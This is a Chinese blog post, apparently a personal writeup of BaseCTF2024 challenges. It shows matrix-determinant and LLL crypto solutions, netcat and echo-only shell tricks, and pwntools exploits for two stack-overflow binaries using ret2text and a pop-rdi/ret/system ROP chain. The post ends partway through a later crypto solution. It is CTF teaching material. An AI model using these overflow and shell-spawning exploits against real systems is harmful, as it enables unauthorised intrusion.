@@ -1,0 +1,832 @@
+<!DOCTYPE html>
+<html lang="zh">
+        <head>
+                <meta charset="UTF-8">
+<meta name="viewport" content="width=device-width, initial-scale=1.0">
+<title>[BaseCTF2024]sudopacman个人Writeup(包含部分Crypto, MISC与Pwn) - CryingN的个人博客</title>
+<meta name="description" content="该题主要考察对代数中行列式的掌握. 我们已知存在一个矩阵A: A=\begin{bmatrix} flag &amp; 0 &amp; 0 \\ 0 &amp; a &amp; b \\ 0 &amp; c &amp; d \end{bmatrix} 其中 为随机数, 我们明显可以将其看作一个分块矩阵: A=\begin{bmatrix} flag &amp; 0 \\ 0...">
+<meta name="author" content="CryingN">
+<meta name="keywords" content="[BaseCTF2024]sudopacman个人Writeup(包含部分Crypto, MISC与Pwn),密码学,CTF,Linux,Vlang,LLM">
+<meta name="robots" content="index, follow">
+<link rel="shortcut icon" href="https://q1.qlogo.cn/g?b=qq&nk=2053401695&s=640">
+<link rel="stylesheet" href="/static/css/style.css">
+<script src="/static/js/main.js" defer></script>
+
+		<script>
+	window.MathJax = {
+		tex: {
+			inlineMath: [['$', '$'], ['\\(', '\\)']],
+			displayMath: [['$$', '$$'], ['\\[', '\\]']],
+			processEscapes: true
+		},
+		options: {
+			skipHtmlTags: ['script', 'noscript', 'style', 'textarea', 'pre', 'code']
+		}
+	};
+</script>
+<script async src="https://unpkg.com/mathjax@3/es5/tex-chtml.js"></script>
+
+        </head>
+        <body>
+                <div class="container">
+                        <aside class="sidebar">
+	<img src="https://q1.qlogo.cn/g?b=qq&nk=2053401695&s=640" alt="CryingN" class="avatar">
+	<h2 class="name">CryingN</h2>
+	<p class="motto">早安, 晚安, 谢谢, 再见。</p>
+
+	<div class="contact-info">
+		<div class="contact-item"><span class="label">QQ    </span><span>2053401695</span></div>
+		<div class="contact-item"><span class="label">Email </span><span><a href="mailto:cryingnights7v@qq.com">cryingnights7v@qq.com</a></span></div>
+		<div class="contact-item"><span class="label">GitHub</span><span><a href="https://github.com/cryingn" target="_blank">CryingN</a></span></div>
+	</div>
+	<nav class="sidebar-toc">
+  <h3 class="toc-title">目录</h3>
+  <ul class="toc-list">
+    <li class="toc-level-1"><a href="#Week1Crypto">Week1(Crypto)</a></li>
+    <li class="toc-level-2"><a href="#ez_math">ez_math</a></li>
+    <li class="toc-level-3"><a href="#题目">题目</a></li>
+    <li class="toc-level-3"><a href="#EXP">EXP</a></li>
+    <li class="toc-level-2"><a href="#mid_math">mid_math</a></li>
+    <li class="toc-level-3"><a href="#题目-2">题目</a></li>
+    <li class="toc-level-3"><a href="#EXP-2">EXP</a></li>
+    <li class="toc-level-1"><a href="#Week1Pwn">Week1(Pwn)</a></li>
+    <li class="toc-level-2"><a href="#签个到吧">签个到吧</a></li>
+    <li class="toc-level-3"><a href="#分析-3">分析</a></li>
+    <li class="toc-level-2"><a href="#echo">echo</a></li>
+    <li class="toc-level-3"><a href="#题目描述">题目描述</a></li>
+    <li class="toc-level-3"><a href="#分析-4">分析</a></li>
+    <li class="toc-level-2"><a href="#Ret2text">Ret2text</a></li>
+    <li class="toc-level-3"><a href="#反编译与分析">反编译与分析</a></li>
+    <li class="toc-level-3"><a href="#EXP-3">EXP</a></li>
+    <li class="toc-level-2"><a href="#我把她丢了">我把她丢了</a></li>
+    <li class="toc-level-3"><a href="#反编译与分析-2">反编译与分析</a></li>
+    <li class="toc-level-3"><a href="#EXP-4">EXP</a></li>
+    <li class="toc-level-1"><a href="#Week2Crypto">Week2(Crypto)</a></li>
+    <li class="toc-level-2"><a href="#mid_math2">mid_math2</a></li>
+    <li class="toc-level-3"><a href="#题目-3">题目</a></li>
+    <li class="toc-level-3"><a href="#解析">解析</a></li>
+    <li class="toc-level-3"><a href="#EXP-5">EXP</a></li>
+    <li class="toc-level-1"><a href="#Week2MISC">Week2(MISC)</a></li>
+    <li class="toc-level-2"><a href="#黑丝上的flag">黑丝上的flag</a></li>
+    <li class="toc-level-3"><a href="#题目-4">题目</a></li>
+    <li class="toc-level-3"><a href="#解析-2">解析</a></li>
+    <li class="toc-level-3"><a href="#EXP-6">EXP</a></li>
+    <li class="toc-level-1"><a href="#Week3crypto">Week3(crypto)</a></li>
+    <li class="toc-level-2"><a href="#ez_log">ez_log</a></li>
+    <li class="toc-level-3"><a href="#题目-5">题目</a></li>
+    <li class="toc-level-3"><a href="#解析-3">解析</a></li>
+    <li class="toc-level-3"><a href="#EXP-7">EXP</a></li>
+    <li class="toc-level-1"><a href="#Week3MISC">Week3(MISC)</a></li>
+    <li class="toc-level-2"><a href="#白丝上的flag">白丝上的flag</a></li>
+    <li class="toc-level-3"><a href="#题目-6">题目</a></li>
+    <li class="toc-level-3"><a href="#解析-4">解析</a></li>
+    <li class="toc-level-1"><a href="#Week4crypto">Week4(crypto)</a></li>
+    <li class="toc-level-2"><a href="#hard_math">hard_math</a></li>
+    <li class="toc-level-3"><a href="#题目-7">题目</a></li>
+    <li class="toc-level-3"><a href="#解析-5">解析</a></li>
+    <li class="toc-level-3"><a href="#EXP-8">EXP</a></li>
+    <li class="toc-level-1"><a href="#Week3MISC-2">Week3(MISC)</a></li>
+    <li class="toc-level-2"><a href="#osc">osc</a></li>
+  </ul>
+</nav>
+</aside>
+
+
+			<main class="main-content">
+				<nav class="blog-nav">
+                <a href="/zh-CN/index.html" class="nav-item">我的主页</a>
+                <a href="/zh-CN/posts.html" class="nav-item">文章</a>
+		<a href="/zh-CN/footprint.html" class="nav-item">足迹</a>
+                <a href="/zh-CN/friends.html" class="nav-item">友链</a>
+                <a href="/zh-CN/cv.html" class="nav-item">简历</a>
+</nav>
+
+				<!--<h1>2024-08-22-basectf_crypto</h1>-->
+				<div class="mobile-profile-inline">
+	<div class="mp-header">
+		<img src="https://q1.qlogo.cn/g?b=qq&nk=2053401695&s=640" alt="CryingN"  class="mp-avatar">
+		<div class="mp-meta">
+			<span class="mp-name">CryingN</span>
+			<span class="mp-motto">早安，晚安，谢谢，再见。</span>
+		</div>
+		<button class="mp-contact-btn" id="contactBtn">
+			💬 联系
+		</button>
+	</div>
+	<div class="mp-dropdown" id="contactDropdown">
+                <div class="mp-dropdown-item"><span>QQ:</span>2395233099</div>
+                <div class="mp-dropdown-item"><span>Email:</span><a href="mailto:cryingnights7v@qq.com">cryingnights7v@qq.com</a></div>
+                <div class="mp-dropdown-item"><span>GitHub:</span><a href="https://github.com/cryingn" target="_blank">cryingn</a></div>
+	</div>
+</div>
+
+
+				<article class="post-content">
+                        		<p><!-- post.html --></p><h2 id="BaseCTF2024sudopacman个人Writeup包含部分Crypto-MISC与Pwn">[BaseCTF2024]sudopacman个人Writeup(包含部分Crypto, MISC与Pwn)</h2><h1 id="Week1Crypto">Week1(Crypto)</h1><h2 id="ez_math">ez_math</h2><p>该题主要考察对代数中行列式的掌握.</p><h3 id="题目">题目</h3><h4 id="task">task</h4><pre><code>import numpy as np
+from Crypto.Util.number import *
+
+a, b, c, d = [getPrime(128) for _ in range(4)]
+point1 = a * d
+point2 = b * c
+matrix2 = [[0, a, b], [0, c, d]]
+
+flag = b"vyctf{test_flag}"
+flag = bytes_to_long(flag)
+
+def randomArray():
+    upper = [[1, 0, 0], [0, 1, 0], [0, 0, 1]]
+    low = [[1, 0, 0], [0, 1, 0], [0, 0, 1]]
+    for i in range(3):
+        for j in range(i+1, 3):
+            upper[i][j] = getPrime(128)
+            low[j][i] = getPrime(128)
+    result = np.array(upper) @ np.array(low)
+    return result
+
+A = np.array([[flag, 0, 0]] + matrix2)
+B = randomArray()
+MAT = A @ B
+
+print(point1)
+print(point2)
+print(MAT)
+'''
+81311989977387451668874941430338257071014446363574678418784365496344582666849
+33057017600009729208384496757075537085301614200117584995338336257846046305771
+[[27946539127558634550260328842774768382284228855493793321977765592483052720891089914327074421994212991548713007103916346235907210700468874119
+  12746215308222919663581249923954804223696039526060889660432132715658881068248395657778457378460433022923383943453512377081482379817812509158
+  38950026103717954346582831819694411312667649197656828555477064282014137949941775913023870290529406517]
+ [15704422103650016650429304950255206186334814115692743710199465440122888440574451079743335027448732409013393593827085
+  21917323070132694922086886658852071097488099875542617384997994075892695260734651679923576537198873049431041157400883
+  66975198916854677961309171374284660865377281114011862647946805687039892721262]
+ [9298167017438631472676758380254209408658263280953282683670864101771109464884120301525964984820849011313871503174357
+  12976659003191821238978464224740222181158574655214270138537349794385602562218218519987157679149406447951468669396555
+  39654218502593047619465990745717713063319452352531140443027446816425464289936]]
+'''</code></pre><h4 id="分析">分析</h4><p>我们已知存在一个矩阵A:</p><div class="math-block">$$A=\begin{bmatrix}
+flag & 0 & 0 \\
+0 & a & b \\
+0 & c & d
+\end{bmatrix}$$</div><p>其中 $a, b, c, d$ 为随机数, 我们明显可以将其看作一个分块矩阵:</p><div class="math-block">$$A=\begin{bmatrix}
+flag & 0 \\
+0 & A_{abcd}
+\end{bmatrix}, \\
+A_{abcd}=\begin{bmatrix}
+a & b \\
+c & d
+\end{bmatrix}$$</div><p>即对A求行列式有:</p><div class="math-block">$$|A|=|flag|*|A_{abcd}|$$</div><p>对于二阶矩阵我们可以计算:</p><div class="math-block">$$|A_{abcd}|=a*d-b*c$$</div><p>其中已给出<code>point1</code>, <code>point2</code>, 我们可以计算出矩阵$B$的行列式, 即只需要知道矩阵的行列式即可求出flag, 对于矩阵B有:</p><div class="math-block">$$B = B_{upper} * B_{low}$$</div><p>其中 B_{upper} 为主对角线为1的上三角矩阵, B_{low} 为主对角线为1的下三角矩阵, 稍微了解高等代数可以得知:</p><div class="math-block">$$|B|=1$$</div><p>又有:</p><div class="math-block">$$MAT = A * B$$</div><p>故有:</p><div class="math-block">$$|MAT| = |A|$$</div><p>我们可以通过以下方式计算flag:</p><div class="math-block">$$flag = |flag| = \frac{|MAT|}{|A_{abcd}|}$$</div><h3 id="EXP">EXP</h3><pre><code>point1 = 81311989977387451668874941430338257071014446363574678418784365496344582666849
+point2 = 33057017600009729208384496757075537085301614200117584995338336257846046305771
+MAT = [
+        [27946539127558634550260328842774768382284228855493793321977765592483052720891089914327074421994212991548713007103916346235907210700468874119,
+         12746215308222919663581249923954804223696039526060889660432132715658881068248395657778457378460433022923383943453512377081482379817812509158,
+         38950026103717954346582831819694411312667649197656828555477064282014137949941775913023870290529406517],
+        [15704422103650016650429304950255206186334814115692743710199465440122888440574451079743335027448732409013393593827085,
+         21917323070132694922086886658852071097488099875542617384997994075892695260734651679923576537198873049431041157400883,
+         66975198916854677961309171374284660865377281114011862647946805687039892721262],
+        [9298167017438631472676758380254209408658263280953282683670864101771109464884120301525964984820849011313871503174357,
+         12976659003191821238978464224740222181158574655214270138537349794385602562218218519987157679149406447951468669396555,
+         39654218502593047619465990745717713063319452352531140443027446816425464289936
+         ]
+    ]
+from sage.all import *
+from Crypto.Util.number import *
+print(long_to_bytes(det(matrix(MAT)) // (point1 - point2)))
+# b"vyctf{You_know_algebra!!!}</code></pre><h2 id="mid_math">mid_math</h2><h3 id="题目-2">题目</h3><h4 id="task-2">task</h4><pre><code>import numpy as np
+from Crypto.Util.number import *
+
+a, b, c, d = [getPrime(128) for _ in range(4)]
+point1 = a * d
+point2 = b * c
+matrix2 = [[0, a, b], [0, c, d]]
+
+flag = b"flag{test_flag}"
+flag = bytes_to_long(flag)
+
+def randomArray():
+    upper = [[1, 0, 0], [0, 1, 0], [0, 0, 1]]
+    low = [[1, 0, 0], [0, 1, 0], [0, 0, 1]]
+    for i in range(3):
+        for j in range(i+1, 3):
+            upper[i][j] = getPrime(128)
+            low[j][i] = getPrime(128)
+
+    result = np.array(upper) @ np.array(low)
+    return result
+
+A = np.array([[flag, 0, 0]] + matrix2)
+B = randomArray()
+C = randomArray()
+MAT =  C @ A @ B
+
+print(point1)
+print(point2)
+print(MAT)
+
+'''
+65540596822333029826884315503808996273733737079814345540607878287618419734231
+45151244176940366132774311848077675849486332018843894072137609985463616792271
+[[9259505595451159514948336330303511539525155092949382077995385373332083424570340733825203563332256599256361679775371565817159463557158551820090084800254999338417057682355404780422980119717238594927467956675771042145306399815569005775907169857728757334979422594358
+  3700462282298785820527479428312072678870010244861115107206951164684911761755437333209293039456840068340334559453608012512177623936248784897843503284633804083281388001236742261832974291349480314135560368365574114042082002559069958228523318326290833422846224288247
+  20791012146351643571145217310876690226642338279942557085580439219377325884045305279931904540467264182713135410067252835618936836675270813727053937054168296298149405902638242278868020381541490973458957704137657413376043351193]
+ [3802535350808074374431476757195874789213113083310705049856269457737583463559458126494122484246497049005001474007088865512110432486291568737501434666990689483191924384489484665070592656641925905986397402822195880143437724155134584374613878027218950975919679551229
+  1519642544380087919293814751485424198320747098741960781639133554268321708273309194651985562222274023623071346914239982055028526526058064787882720065775210796950963778381575914964024929110539407721461321785325399699126116201001806816030960662346173275101476487421
+  8538097185709421082644083672229287227818939415260987123718318427750267353075860559170390896769087600458156859498331152566368881938040799840806164389020986990994328370205184734637870147251004626759120887684269603636183629300]
+ [17987668490992083132878642797176089621188858356259455169173987325310681186627844776077058221612169421636403546746899152917309634315569997105261046388995579843528014810244648968375990949478033964619008761814039733347955609163
+  7188579142941521685422767412932555782658469950638690886255638896617687421517941457682493542615460990114218059246938237257830976937359020731335958068934235967457123039874441635435388736524907036941379695243043923900290273902
+  40388963560266769813551191613694768219344365780650048155838802242681775019274045964917142477325170274191702615504062392461666558731638338001971723737440974198823443420018559746335727687]]
+'''</code></pre><h4 id="分析-2">分析</h4><p>与ez_math相同, 只不过再加了以组C矩阵进行混淆, 无法再使用gcd或直接分解质数求解.</p><h3 id="EXP-2">EXP</h3><pre><code>point1 = 65540596822333029826884315503808996273733737079814345540607878287618419734231
+point2 = 45151244176940366132774311848077675849486332018843894072137609985463616792271
+
+MAT = [[9259505595451159514948336330303511539525155092949382077995385373332083424570340733825203563332256599256361679775371565817159463557158551820090084800254999338417057682355404780422980119717238594927467956675771042145306399815569005775907169857728757334979422594358,
+  3700462282298785820527479428312072678870010244861115107206951164684911761755437333209293039456840068340334559453608012512177623936248784897843503284633804083281388001236742261832974291349480314135560368365574114042082002559069958228523318326290833422846224288247,
+  20791012146351643571145217310876690226642338279942557085580439219377325884045305279931904540467264182713135410067252835618936836675270813727053937054168296298149405902638242278868020381541490973458957704137657413376043351193],
+ [3802535350808074374431476757195874789213113083310705049856269457737583463559458126494122484246497049005001474007088865512110432486291568737501434666990689483191924384489484665070592656641925905986397402822195880143437724155134584374613878027218950975919679551229,
+  1519642544380087919293814751485424198320747098741960781639133554268321708273309194651985562222274023623071346914239982055028526526058064787882720065775210796950963778381575914964024929110539407721461321785325399699126116201001806816030960662346173275101476487421,
+  8538097185709421082644083672229287227818939415260987123718318427750267353075860559170390896769087600458156859498331152566368881938040799840806164389020986990994328370205184734637870147251004626759120887684269603636183629300],
+ [17987668490992083132878642797176089621188858356259455169173987325310681186627844776077058221612169421636403546746899152917309634315569997105261046388995579843528014810244648968375990949478033964619008761814039733347955609163,
+  7188579142941521685422767412932555782658469950638690886255638896617687421517941457682493542615460990114218059246938237257830976937359020731335958068934235967457123039874441635435388736524907036941379695243043923900290273902,
+  40388963560266769813551191613694768219344365780650048155838802242681775019274045964917142477325170274191702615504062392461666558731638338001971723737440974198823443420018559746335727687]]
+from sage.all import *
+from Crypto.Util.number import *
+print(long_to_bytes(det(matrix(MAT)) // (point1 - point2)))
+
+# b'BaseCTF{E439646E-1768-18B3-DC4B-483C40C5340C}'</code></pre><h1 id="Week1Pwn">Week1(Pwn)</h1><h2 id="签个到吧">签个到吧</h2><h3 id="分析-3">分析</h3><p>题目主要考察新生对pwn题连接的应用, 这里我们推荐使用<code>VY-netcat</code>, 同样直接下载<code>Gnu-netcat</code>或<code>openbsd-netcat</code>使用方法相同.</p><p>打开容器创建实例, 例如<code>challenge.basectf.fun:29866</code>.</p><p>netcat的地址如下:</p><ul>
+<li>gitee: https://gitee.com/cryingn/vy-netcat</li>
+<li>github: https://atomgit.com/cryingn/vy-netcat</li>
+</ul><p>找到<code>发行版</code>/<code>Releases</code>, 直接下载最新版本, 当前已支持linux与windows, 当然也可以考虑自行下载源码进行编译.</p><p>使用方式, 在下载位置输入:</p><pre><code>./nc challenge.basectf.fun 29866</code></pre><p>连接成功后, 输入以下代码拿到flag.</p><pre><code>cat flag</code></pre><h2 id="echo">echo</h2><h3 id="题目描述">题目描述</h3><p>binsh目录下只有echo？ echo flag??</p><h3 id="分析-4">分析</h3><p>使用方式同上, 本题在docker环境设置时去掉了其他指令, 只留下了<code>bin/echo</code>, <code>bin/sh</code>.</p><p>故可以考虑使用<code>echo</code>直接拿到flag:</p><pre><code>echo *          # 查看文件
+echo "$(&lt;flag)" # 查看flag文件内容</code></pre><p>拿到flag.</p><h2 id="Ret2text">Ret2text</h2><p>本题是简单的栈溢出类题目, 主要考察pwntools与反编译的理解.</p><h3 id="反编译与分析">反编译与分析</h3><p>本题使用的反编译工具为<a href="https://gitee.com/retdec/retdec">retdec</a>, 是一款终端下的反编译工具, 当前<strong>avast</strong>已停止维护, 有<strong>VYCMa</strong>继续接手维护.</p><p>在终端反编译task文件:</p><pre><code>[root_cn@archlinux pwn]$ retdec task
+...(反编译日志)
+[root_cn@archlinux pwn]$ cat task.c | head -n 17 | tail -n +12
+int main(int argc, char ** argv) {
+    // 0x401176
+    int64_t buf; // bp-40, 0x401176
+    read(0, &amp;buf, 256);
+    return 0;
+}</code></pre><p>从task.c可以发现<code>buf</code>到溢出位置为40, <code>read()</code>函数的读取数却有256, 明显的栈溢出.</p><pre><code>[root_cn@archlinux pwn]$ cat task.dsm | head -n 143 | tail -n +137
+0x4011bb:   48 8d 05 58 0e 00 00        lea rax, [rip + 0xe58]
+0x4011c2:   48 89 c7                    mov rdi, rax
+0x4011c5:   b8 00 00 00 00              mov eax, 0
+0x4011ca:   e8 a1 fe ff ff              call 0x401070 &lt;system&gt;
+0x4011cf:   90                          nop
+0x4011d0:   5d                          pop rbp
+0x4011d1:   c3                          ret</code></pre><p>找到很明显的后门, 故只需要溢出后让地址指向后门地址, 可以拿到flag, 开始构造EXP.</p><h3 id="EXP-3">EXP</h3><pre><code>from pwn import *
+
+true_log = "\033[32m[True]\033[0m "
+false_log = "\033[31m[False]\033[0m "
+warn_log = "\033[33m[Warn]\033[0m "
+choose_log = "\033[34m[Choose]\033[0m "
+choose_true = {'yes','y','Y'}
+
+the_io:str
+
+def io(bin_file, url_port=""):
+    global the_io, the_elf
+    if url_port == "":
+        if ".py" in bin_file:
+            import subprocess
+            args = [1,2]
+            the_io = python_connect()
+            subprocess.call(['python', bin_file] + args)
+        else:
+            the_io = process(bin_file)
+            the_elf = ELF(bin_file)
+    else:
+        url, port = url_port.split(":")
+        the_io = remote(url, port)
+        try:
+            the_elf = ELF(bin_file)
+        except:
+            print(warn_log + "无法获取ELF.")
+    return the_io
+
+pwn     = lambda                    : gdb.attach(the_io)
+r       = lambda                    : the_io.recv()
+rl      = lambda                    : the_io.recvline()
+ru      = lambda load               : the_io.recvuntil(load)
+ra      = lambda                    : the_io.recvall()
+s       = lambda data               : the_io.send(data+b"\n")
+sa      = lambda load, data         : the_io.sendafter(load, data+b"\n")
+shell   = lambda                    : the_io.interactive()
+
+plt     = lambda function           : the_elf.plt[function]
+
+log     = lambda level, os="linux", arch="amd64": context(os='linux',arch='amd64', log_level="critical") if level else context(os='linux',arch='amd64', log_level="debug")
+
+io("./task", "challenge.basectf.fun:49666")
+log(True)
+payload = b'a' * 40 + p64(0x4011bb)
+s(payload)
+shell()</code></pre><h2 id="我把她丢了">我把她丢了</h2><h3 id="反编译与分析-2">反编译与分析</h3><pre><code>[root_cn@archlinux pwn]$ cat task.c | head -n 44 | tail -n +39
+int64_t vuln(void) {
+    // 0x401217
+    puts("I lost her, what should I do? Help me find her.");
+    int64_t buf; // bp-120, 0x401217
+    return read(0, &amp;buf, 336);
+}</code></pre><p>同样在120位溢出, 但是可写入336位, 可以尽情制造.</p><pre><code>[root_cn@archlinux pwn]$ cat task.dsm | head -n 159 | tail -n +150
+; function: shell at 0x4011fd -- 0x401217
+0x4011fd:   f3 0f 1e fa                 endbr64
+0x401201:   55                          push rbp
+0x401202:   48 89 e5                    mov rbp, rsp
+0x401205:   48 8d 05 04 0e 00 00        lea rax, [rip + 0xe04]
+0x40120c:   48 89 c7                    mov rdi, rax
+0x40120f:   e8 6c fe ff ff              call 0x401080 &lt;system&gt;
+0x401214:   90                          nop
+0x401215:   5d                          pop rbp
+0x401216:   c3                          ret</code></pre><p>虽然有system, 但是找不到/bin/sh, 拿到shell需要几个条件:</p><blockquote>rdi指向 <code>/bin/sh</code></blockquote><blockquote>rsi = 0</blockquote><blockquote>rdi = 0</blockquote><blockquote>rax = 0x3b</blockquote><blockquote>syscall</blockquote><p>我们可以人工去进行构造, 找到几个关键部分: .text的<code>/bin/sh</code>, 删除rdi的指令, 构造以下payload:</p><pre><code>pop_rdi = p64(0x401196) #函数位置
+binsh = p64(0x402008)   #.text 上的'/bin/sh'位置
+sh = p64(0x401084)      #指向到&lt;system&gt;本身.
+
+payload = b"a" * 120 + pop_rdi + binsh + sh</code></pre><p>然后翻车了, 根本拿不到shell, 以下是原理(我是穷举出来的):</p><blockquote>我们先用pop rdi ret把bin/sh字符串地址放在rdi然后在调用system函数即可.</blockquote><p>缺个返还, 这下可以构造正确的EXP了.</p><h3 id="EXP-4">EXP</h3><pre><code>from pwn import *
+
+true_log = "\033[32m[True]\033[0m "
+false_log = "\033[31m[False]\033[0m "
+warn_log = "\033[33m[Warn]\033[0m "
+choose_log = "\033[34m[Choose]\033[0m "
+choose_true = {'yes','y','Y'}
+
+the_io:str
+context(os='linux',arch='amd64', log_level="debug")
+
+def io(bin_file, url_port=""):
+    global the_io, the_elf
+    if url_port == "":
+        if ".py" in bin_file:
+            import subprocess
+            args = [1,2]
+            the_io = python_connect()
+            subprocess.call(['python', bin_file] + args)
+        else:
+            the_io = process(bin_file)
+            the_elf = ELF(bin_file)
+    else:
+        url, port = url_port.split(":")
+        the_io = remote(url, port)
+        try:
+            the_elf = ELF(bin_file)
+        except:
+            print(warn_log + "无法获取ELF.")
+    return the_io
+
+pwn     = lambda                    : gdb.attach(the_io)
+r       = lambda                    : the_io.recv()
+rl      = lambda                    : the_io.recvline()
+ru      = lambda load               : the_io.recvuntil(load)
+ra      = lambda                    : the_io.recvall()
+s       = lambda data               : the_io.send(data+b"\n")
+sa      = lambda load, data         : the_io.sendafter(load, data+b"\n")
+shell   = lambda                    : the_io.interactive()
+
+plt     = lambda function           : the_elf.plt[function]
+
+log     = lambda level, os="linux", arch="amd64": context(os='linux',arch='amd64', log_level="critical") if level else context(os='linux',arch='amd64', log_level="debug")
+
+io("task", "challenge.basectf.fun:49666")
+
+log(True)
+#pwn()
+
+pop_rdi = p64(0x401196) #函数位置
+binsh = p64(0x402008)   #.text 上的'/bin/sh'位置
+ret = p64(0x401197)     # ret指令, 和哪个函数无关
+sh = p64(0x401084)      #指向到&lt;system&gt;本身.
+
+payload = b"a" * 120 + pop_rdi + binsh + ret + sh
+
+sa(b"I lost her, what should I do? Help me find her.", payload)
+
+shell()</code></pre><h1 id="Week2Crypto">Week2(Crypto)</h1><h2 id="mid_math2">mid_math2</h2><h3 id="题目-3">题目</h3><pre><code>import numpy as np
+from Crypto.Util.number import *
+
+a, b, c = [getPrime(128) for _ in range(3)]
+d, e, f, h, i, j = [getPrime(1024) for _ in range(6)]
+A = [[a, b, c], [d, e, f], [h, i, j]]
+
+flag = b"flag{test_flag}"
+flag = bytes_to_long(flag)
+
+def prod(myList):
+    result = 1
+    for i in myList:
+        result = result * i
+    return result
+
+def randomArray():
+    upper = [[1, 0, 0], [0, 1, 0], [0, 0, 1]]
+    low = [[1, 0, 0], [0, 1, 0], [0, 0, 1]]
+    for i in range(3):
+        for j in range(i+1, 3):
+            upper[i][j] = getPrime(128)
+            low[j][i] = getPrime(128)
+    result = np.array(upper) @ np.array(low)
+    return result
+
+e = getPrime(18)
+N = getPrime(1024)
+C = randomArray()
+#MAT = C @ A @ B
+MAT = C @ A
+c = pow(flag, e, prod(A[0]))
+
+print(MAT)
+print(f'c = {c}')
+print(f'e = {e}')
+
+'''
+[[9194428734244577957135736828947112370812209206819996917633266069359894211949655026549592464237531352518967649750275097282532736237822915630766535634248987628113137246739472264614337707439494149796414126558156060870508338278038269649101921703583149322486905552569052814106532234864028314925118581658029792157851338427975728108000711353532410024128431635933014226306706319591106081211872
+  7052600738698435126221697697810087514520765619736355003187836563546493264420232197860875416948961661231812045406188307561458872254314061097960625042149316957446344556490001927621879295417925720004568332344856366002394724202261454916368122811414228043610804718983599804179657247820737462743875143882925818085495573474169110616761320858675303922740882169073395416895304752909979711051264
+  13094262565727554986668133240216117564284263232131011542877585146452802164148464500319291219458081531317231044962383872061004846788004747813785963603455919882739054992075130196548494850105124430477756818974520035883861936342117869122455996838023977818945511119955390136020375974150407580576040034808588694313922810340598787633148909527275716235390356737099830131958338026891256778602432]
+ [7291452286171544741377496447735677778433522048452394999757158120018504601116506253897733192493798837108269469756414516913436198353934250444263790689101779479157541198872731006007031448329354826004420971505929629537584453480285628607579031078497417101681028600589030661495031531644755072500393418929237208836713910921969937998825721580514845395852889662758886414966066733340052235985735
+  5592919719754926663830816961667268104316637431189640788304536404157195458040686322901848820171568258023938724485177544141303597034389473064509506247034833050568643394732003598890104462382321956436508366359718039669456303596542945687737870352569084995858128262046585579724537002100295978230177579835256681774512205534970583421138287684468047290246482431883957170924203400422234299829407
+  10384135162743100269852365857770153822630076412853981379757028821332622753962517667857057209221058533163475030678127399042436975886694593504673386134198042731671320468065688239424934644173240507619471360908786669070898288638067852779718549009532013299792474712979659423962779677856135791013599792822988457540442172903145046394648862567656330868441373023488569784114231877910285319620037]
+ [34946383530632295853235791100380055176686898072752599942691162027311662041417740482507624946631032260410440329949488242706004902881977357811370156793240362927747354453547446315050117795844866771053429455608334265986953931753411938119703800489233043034369650346216548318254326462336573090313788936967898128977445514764945671848611612198443909056919
+  26805677375585831510259621878357023272222175103906204143689109861471123435549853025410319713500257027420994041712736040084303902812241806295302385126726161281240831030434347236854521776375408982352155894199700974681768432734155312616453345950508256035721377179651166114898547487082749355033867559583905997404388549346221139007108462958001461826337
+  49768956277664050500387501949373949828589012443212214016088015478826178759698946452495063308332332373728223252613132611904477061717762261927498754849913008747980442098787524359755695519989286304445175440218168145037681791003471134417445542856715034633656861298596197935068562189476201463465706711744838395255326376049859058504891392128431832044455]]
+c = 11781599055433308033432930805524658061560499523533841161297213162869735414528038973998414585008473948613388691447093
+e = 160907
+'''</code></pre><h3 id="解析">解析</h3><p>这是什么? 格一下, 其实这次的出题思路和mid_math还是基本一致的, 不过数学概念不太一样, 顺便塞了rsa加密防暴力计算.</p><h3 id="EXP-5">EXP</h3><pre><code>from sage.all import *
+from Crypto.Util.number import *
+
+MAT = [[9194428734244577957135736828947112370812209206819996917633266069359894211949655026549592464237531352518967649750275097282532736237822915630766535634248987628113137246739472264614337707439494149796414126558156060870508338278038269649101921703583149322486905552569052814106532234864028314925118581658029792157851338427975728108000711353532410024128431635933014226306706319591106081211872,
+  7052600738698435126221697697810087514520765619736355003187836563546493264420232197860875416948961661231812045406188307561458872254314061097960625042149316957446344556490001927621879295417925720004568332344856366002394724202261454916368122811414228043610804718983599804179657247820737462743875143882925818085495573474169110616761320858675303922740882169073395416895304752909979711051264,
+  13094262565727554986668133240216117564284263232131011542877585146452802164148464500319291219458081531317231044962383872061004846788004747813785963603455919882739054992075130196548494850105124430477756818974520035883861936342117869122455996838023977818945511119955390136020375974150407580576040034808588694313922810340598787633148909527275716235390356737099830131958338026891256778602432],
+ [7291452286171544741377496447735677778433522048452394999757158120018504601116506253897733192493798837108269469756414516913436198353934250444263790689101779479157541198872731006007031448329354826004420971505929629537584453480285628607579031078497417101681028600589030661495031531644755072500393418929237208836713910921969937998825721580514845395852889662758886414966066733340052235985735,
+  5592919719754926663830816961667268104316637431189640788304536404157195458040686322901848820171568258023938724485177544141303597034389473064509506247034833050568643394732003598890104462382321956436508366359718039669456303596542945687737870352569084995858128262046585579724537002100295978230177579835256681774512205534970583421138287684468047290246482431883957170924203400422234299829407,
+  10384135162743100269852365857770153822630076412853981379757028821332622753962517667857057209221058533163475030678127399042436975886694593504673386134198042731671320468065688239424934644173240507619471360908786669070898288638067852779718549009532013299792474712979659423962779677856135791013599792822988457540442172903145046394648862567656330868441373023488569784114231877910285319620037],
+ [34946383530632295853235791100380055176686898072752599942691162027311662041417740482507624946631032260410440329949488242706004902881977357811370156793240362927747354453547446315050117795844866771053429455608334265986953931753411938119703800489233043034369650346216548318254326462336573090313788936967898128977445514764945671848611612198443909056919,
+  26805677375585831510259621878357023272222175103906204143689109861471123435549853025410319713500257027420994041712736040084303902812241806295302385126726161281240831030434347236854521776375408982352155894199700974681768432734155312616453345950508256035721377179651166114898547487082749355033867559583905997404388549346221139007108462958001461826337,
+  49768956277664050500387501949373949828589012443212214016088015478826178759698946452495063308332332373728223252613132611904477061717762261927498754849913008747980442098787524359755695519989286304445175440218168145037681791003471134417445542856715034633656861298596197935068562189476201463465706711744838395255326376049859058504891392128431832044455]]
+
+c = 11781599055433308033432930805524658061560499523533841161297213162869735414528038973998414585008473948613388691447093
+e = 160907
+
+def prod2(myList):
+    result = 1
+    for i in myList:
+        result = result * (abs(i) - 1)
+    return result
+
+def prod(myList):
+    result = 1
+    for i in myList:
+        result = result * abs(i)
+    return result
+
+MAT = matrix(MAT)
+n = prod(MAT.LLL()[0])
+phin = prod2(MAT.LLL()[0])
+d = pow(e, -1, phin)
+flag = long_to_bytes(pow(c, d, n))
+print(flag)
+
